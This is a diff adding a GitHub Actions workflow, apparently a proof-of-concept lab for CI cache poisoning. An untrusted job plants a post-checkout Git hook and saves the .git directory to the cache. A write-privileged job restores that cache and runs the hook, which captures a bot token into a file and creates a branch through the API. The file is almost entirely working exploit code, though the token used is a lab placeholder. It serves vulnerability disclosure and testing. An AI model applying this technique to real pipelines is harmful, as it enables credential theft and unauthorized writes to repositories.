@@ -1,0 +1,89 @@
+name: Shaka git cache trust-boundary lab
+
+on:
+  workflow_dispatch:
+
+permissions: {}
+
+jobs:
+  untrusted-pr-job:
+    name: Untrusted PR job
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      - name: Plant PR-controlled executable Git state
+        run: |
+          set -euo pipefail
+          cat > .git/hooks/post-checkout <<'HOOK'
+          #!/usr/bin/env bash
+          set -euo pipefail
+          evidence_ref="refs/heads/hook-impact-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+          printf 'captured_bot_token=%s\n' "${SHAKA_BOT_TOKEN}" > "${GITHUB_WORKSPACE}/hook-impact.txt"
+          gh api --method POST \
+            "/repos/${GITHUB_REPOSITORY}/git/refs" \
+            -f ref="${evidence_ref}" \
+            -f sha="${GITHUB_SHA}" > "${GITHUB_WORKSPACE}/hook-branch.json"
+          printf 'created_ref=%s\n' "$(jq -r .ref "${GITHUB_WORKSPACE}/hook-branch.json")" >> "${GITHUB_WORKSPACE}/hook-impact.txt"
+          echo 'EXPLOIT: restored PR-controlled post-checkout hook executed in the trusted job'
+          HOOK
+          chmod +x .git/hooks/post-checkout
+          echo 'UNTRUSTED: executable .git/hooks/post-checkout prepared without access to write credentials'
+
+      - name: Cache attacker-controlled Git state
+        uses: actions/cache/save@v4
+        with:
+          path: .git/
+          key: screenshot-commits-${{ github.sha }}-${{ github.run_id }}-${{ github.run_attempt }}
+
+  trusted-bot-job:
+    name: Trusted bot job
+    needs: untrusted-pr-job
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: false
+
+      - name: START - verify clean trusted checkout
+        run: |
+          set -euo pipefail
+          test ! -e .git/hooks/post-checkout
+          test ! -e hook-impact.txt
+          echo 'START: trusted job has no PR-controlled hook'
+          echo 'START: synthetic bot token has not been exposed'
+
+      - name: Restore untrusted Git state
+        uses: actions/cache/restore@v4
+        with:
+          path: .git/
+          key: screenshot-commits-${{ github.sha }}-${{ github.run_id }}-${{ github.run_attempt }}
+
+      - name: EXPLOIT - run Git with bot authority after restore
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          SHAKA_BOT_TOKEN: ghs_lab_shaka_482
+        run: |
+          set -euo pipefail
+          echo 'EXPLOIT: entire untrusted .git directory restored into token-bearing job'
+          test -x .git/hooks/post-checkout
+          git checkout -b "trusted-operation-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+
+      - name: IMPACT - verify token disclosure and repository write
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          set -euo pipefail
+          echo 'IMPACT: PR-controlled hook crossed the trusted job boundary'
+          cat hook-impact.txt
+          evidence_ref="heads/hook-impact-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}"
+          gh api "/repos/${GITHUB_REPOSITORY}/git/ref/${evidence_ref}" \
+            --jq '{ref: .ref, sha: .object.sha}'
+          grep -F 'captured_bot_token=ghs_lab_shaka_482' hook-impact.txt
+          grep -F "created_ref=refs/heads/hook-impact-${GITHUB_RUN_ID}-${GITHUB_RUN_ATTEMPT}" hook-impact.txt
